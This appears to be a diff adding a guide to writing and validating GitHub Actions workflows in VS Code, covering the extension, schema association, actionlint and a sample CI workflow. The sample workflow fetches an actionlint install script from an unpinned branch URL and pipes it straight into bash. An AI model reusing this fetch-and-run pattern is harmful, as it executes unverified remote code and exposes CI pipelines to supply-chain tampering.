+- To use repository-aware features, **sign in with GitHub** through VS Code's account system. It requests the scopes **`repo`** and **`workflow`**.
+- The workspace needs a **Git remote** that points to a GitHub repository, because the extension reads the repo's secrets, variables, environments and runs through the API.
+- GitHub Enterprise Server is supported through settings (`github-enterprise.uri` and `github-actions.use-enterprise`). Verify the exact names in the docs.
+
+#### What it provides
+
+| Capability | Description |
+|---|---|
+| **Syntax and structure validation** | Flags unknown keys, wrong types, missing required keys (`runs-on`, `steps`) |
+| **Expression and context validation** | Flags contexts used where they're not allowed (for example `steps` in `runs-on`, `secrets` in `if`) |
+| **IntelliSense completion** | Suggests keys, event names, runner labels, context properties and functions |
+| **Hover documentation** | Shows docs for keys, contexts and functions, plus the description of an action's inputs |
+| **Action metadata awareness** | Reads the action's `action.yml` to validate `with:` inputs |
+| **Go to definition** | Jumps from `uses: ./.github/actions/x` to the local action |
+| **Repo-aware completion** | Suggests **secrets**, **variables** and **environments** that exist in the repository |
+| **Workflow runs view** | Lists workflows and runs, shows status, logs, and lets you re-run or cancel |
+| **Pinned workflows** | Lets you pin chosen workflows in the sidebar and auto-refresh them |
+| **Trigger from the editor** | Starts `workflow_dispatch` workflows from VS Code |
+| **Secrets and variables management** | View, add and edit repo and environment secrets and variables |
+
+Pinning and refresh behavior is configured through settings such as `github-actions.workflows.pinned.workflows` and `github-actions.workflows.pinned.refresh.enabled`.
+
+#### How IntelliSense gets action metadata
+
+For `uses: owner/repo@ref`, the extension fetches the action's **`action.yml`** (the metadata file defining `inputs`, `outputs`, `runs`) at that ref.
+
+```yaml
+- uses: actions/setup-node@v4
+  with:
+    node-version: 20      # input names, descriptions and defaults come from action.yml
+    cache: npm            # an unknown input here produces a warning
+```
+
+| Metadata item | Editor benefit |
+|---|---|
+| `inputs.<name>` | Completion and validation of `with:` keys, `required: true` flagged if missing |
+| `inputs.<name>.description` and `default` | Shown on hover |
+| `outputs.<name>` | Completion of `steps.<id>.outputs.<name>` |
+| `runs.using` | Distinguishes JavaScript, composite and Docker actions |
+
+Limits: resolution requires network access and the right repository permissions. A **private action** the signed-in account can't read **won't get IntelliSense**. A mutable ref such as `@v4` resolves to whatever it points to **now**, while a SHA-pinned ref gives metadata fixed to that exact version.
+
+### 3. YAML schema completion
+
+The schema defines legal keys, value types and enums. It powers completion, red squiggles and hover text.
+
+#### Default association
+
+The VS Code YAML extension uses SchemaStore, which maps `github-workflow.json` to `.github/workflows/*.{yml,yaml}`. When the GitHub Actions extension is installed, its **workflow-aware language service** supplements this with richer checks.
+
+#### Manual association (settings)
+
+```jsonc
+// .vscode/settings.json
+{
+  "yaml.schemas": {
+    "https://json.schemastore.org/github-workflow.json": ".github/workflows/*.{yml,yaml}",
+    "https://json.schemastore.org/github-action.json": "**/action.{yml,yaml}"
+  }
+}
+```
+
+| Schema | Applies to |
+|---|---|
+| `github-workflow.json` | Workflow files |
+| `github-action.json` | Action metadata files (`action.yml`) |
+
+#### Inline schema modeline
+
+```yaml
+# yaml-language-server: $schema=https://json.schemastore.org/github-workflow.json
+name: CI
+```
+
+#### What schema validation can and cannot do
+
+| Schema catches | Schema can't catch (needs the Actions language service or actionlint) |
+|---|---|
+| Unknown or misspelled keys (`runs_on`) | Whether a **context is allowed** at that location |
+| Wrong type (`timeout-minutes: abc`) | Whether a `needs` target job exists |
+| Missing required keys | Whether an action's **inputs** are valid |
+| Invalid enum values | Expression syntax and type errors inside `${{ }}` |
+| Indentation and syntax errors | Shell script bugs inside `run:` |
+
+### 4. Validation: layers and what each finds
+
+| Layer | When | Typical findings |
+|---|---|---|
+| **Editor (live)** | While typing | Schema errors, context availability, unknown action inputs, undefined secrets and vars |
+| **actionlint (local or pre-commit)** | Before commit | Expression type checks, `needs` cycles and missing IDs, matrix reference errors, shell issues via ShellCheck, deprecated runner labels, and outdated `set-output` use |
+| **Server-side on push** | When the file reaches GitHub | The "Invalid workflow file" error shown in the Actions tab, with line and column |
+| **Runtime** | During the run | Logic errors, failing commands, missing permissions |
+
+#### actionlint
+
+```bash
+# install options: brew install actionlint | go install ... | download binary | Docker
+actionlint                          # lints every file in .github/workflows
+actionlint .github/workflows/ci.yml # one file
+```
+
+```yaml
+# Run actionlint in CI
+- uses: actions/checkout@<full-sha>
+- name: Lint workflows
+  run: actionlint
+```
+
+Common actionlint catches: a `${{ }}` expression with the wrong type, using `matrix.foo` that isn't defined, `runs-on` labels it doesn't recognize, and unquoted shell variables.
+
+#### Reading server-side validation errors
+
+```
+Invalid workflow file: .github/workflows/ci.yml#L12
+The workflow is not valid. .github/workflows/ci.yml (Line: 12, Col: 14):
+Unrecognized named-value: 'steps'. Located at position 1 within expression: steps.build.outputs.x
+```
+
+The error tells you the **file, line and column**, and the failing expression. A workflow with a validation error **does not run**, and shows as a failed workflow file in the Actions tab with no jobs.
+
+### 5. Efficient authoring workflow
+
+1. **Install** the GitHub Actions extension (and the Red Hat YAML extension if you need generic YAML features).
+2. **Sign in** and open a repo that has a GitHub remote.
+3. **Write** with completion: type `on:`, `jobs:`, `runs-on:`, and use the suggested values.
+4. **Resolve squiggles** before committing, hovering for the explanation.
+5. **Run actionlint** (pre-commit hook or CI).
+6. **Push to a branch** and watch the run from the VS Code runs view.
+7. **Iterate** with `workflow_dispatch` plus `inputs` for quick manual re-runs.
+8. **Maintain**: Dependabot for action updates (`package-ecosystem: github-actions`), and re-lint after changes.
+
+```yaml
+# .github/dependabot.yml
+version: 2
+updates:
+  - package-ecosystem: github-actions
+    directory: /
+    schedule:
+      interval: weekly
+```
+
+#### Tips for maintainable workflows
+
+| Practice | Why |
+|---|---|
+| Add `workflow_dispatch` to every workflow | Test without a commit |
+| Give every step a `name` | Easier log reading |
+| Give steps an `id` only when referenced | Avoids noise |
+| Keep a version comment next to SHA pins (`# v4.2.2`) | Readability and Dependabot updates |
+| Add a schema modeline when auto-association fails | Restores completion |
+| Keep YAML formatting consistent (2-space indent) | Fewer diff and parse errors |
+| Use Copilot Chat to explain or draft workflows, then **validate** the output | AI output can contain invalid keys |
+
+#### Combining with anchors (see 2.6)
+
+Anchor and alias support is newer than most editor tooling. If the editor shows errors on `&` or `*` that GitHub accepts, update the extension, or note that the **server-side result is authoritative**.
+
+### 6. Troubleshooting
+
+| Symptom | Likely cause |
+|---|---|
+| No completion or validation | File isn't in `.github/workflows/`, wrong language mode (set to YAML), or the extension is disabled |
+| No secrets or variables suggestions | Not signed in, no GitHub remote, or the token lacks permission |
+| Action inputs not suggested | Private action, no network, or the ref doesn't resolve |
+| Editor says valid, GitHub says invalid | Editor tooling lags the service, or the error is runtime-contextual |
+| Editor flags a valid new feature | Outdated extension or schema |
+| Generic schema complains, extension doesn't (or reverse) | Two language services are active. Check which one reported the diagnostic |
+| Settings ignored | Workspace vs user settings. Check `.vscode/settings.json` |
+
+### 7. Complete example
+
+```yaml
+# yaml-language-server: $schema=https://json.schemastore.org/github-workflow.json
+name: CI
+
+on:
+  pull_request:
+  workflow_dispatch:                 # lets you run it from the VS Code runs view
+
+permissions:
+  contents: read
+
+jobs:
+  lint-workflows:
+    runs-on: ubuntu-24.04
+    steps:
+      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683  # v4.2.2
+      - name: Lint workflow files
+        run: |
+          bash <(curl -s https://raw.githubusercontent.com/rhysd/actionlint/main/scripts/download-actionlint.bash)
+          ./actionlint -color
+
+  test:
+    needs: lint-workflows            # editor validates that this job ID exists
+    runs-on: ${{ matrix.os }}        # matrix is allowed in runs-on; steps/runner would be flagged
+    strategy:
+      matrix:
+        os: [ubuntu-24.04, windows-2025]
+    steps:
+      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683  # v4.2.2
+      - uses: actions/setup-node@39370e3970a6d050c480ffad4ff0ed4d3fdee5af  # v4.1.0
+        with:
+          node-version: 20           # validated against setup-node's action.yml inputs
+          cache: npm
+      - run: npm ci && npm test
+```
 
